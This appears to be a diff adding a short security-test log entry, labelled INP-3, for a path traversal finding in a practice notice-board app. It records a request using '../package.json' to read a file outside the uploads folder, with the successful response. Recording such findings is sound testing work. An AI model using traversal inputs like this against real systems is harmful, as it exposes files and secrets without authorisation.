@@ -1,0 +1,6 @@
+INP-3 path traversal, GET /files?name=../package.json
+HTTP 200
+{
+  "name": "vidyanta-notice-board",
+  ...
+resolved outside uploads/ into practice-target/package.json, own project file only
